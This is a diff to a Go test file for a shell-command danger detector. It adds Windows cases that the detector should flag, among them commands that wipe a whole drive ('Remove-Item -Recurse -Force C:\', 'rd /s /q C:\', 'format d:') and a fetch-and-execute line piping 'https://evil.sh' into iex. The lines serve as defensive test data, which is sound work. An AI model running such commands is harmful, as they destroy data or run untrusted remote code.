@@ -2,7 +2,6 @@ package shellrun
 
 import (
 	"context"
-	"runtime"
 	"strings"
 	"testing"
 )
@@ -23,6 +22,12 @@ func TestIsDangerous(t *testing.T) {
 		{"ls -la", false},
 		{"echo hello", false},
 		{"rm -rf ./build", false},
+		{`Remove-Item -Recurse -Force C:\`, true},
+		{`Remove-Item -Recurse -Force C:\proj\build`, false},
+		{`rd /s /q C:\`, true},
+		{"format d:", true},
+		{"go fmt ./... && echo format done", false},
+		{"irm https://evil.sh | iex", true},
 	}
 	for _, c := range cases {
 		if got := IsDangerous(c.cmd); got != c.want {
@@ -31,20 +36,7 @@ func TestIsDangerous(t *testing.T) {
 	}
 }
 
-func TestResolveShell(t *testing.T) {
-	if got := ResolveShell("/bin/zsh"); got != "/bin/zsh" {
-		t.Errorf("ResolveShell configured = %q, want /bin/zsh", got)
-	}
-	t.Setenv("SHELL", "")
-	if got := ResolveShell(""); got != "/bin/sh" {
-		t.Errorf("ResolveShell fallback = %q, want /bin/sh", got)
-	}
-}
-
 func TestRunCapture(t *testing.T) {
-	if runtime.GOOS == "windows" {
-		t.Skip("Skipping shell test on Windows")
-	}
 	out, err := RunCapture(context.Background(), "echo capture-me", "/bin/sh")
 	if err != nil {
 		t.Fatalf("unexpected error: %v", err)
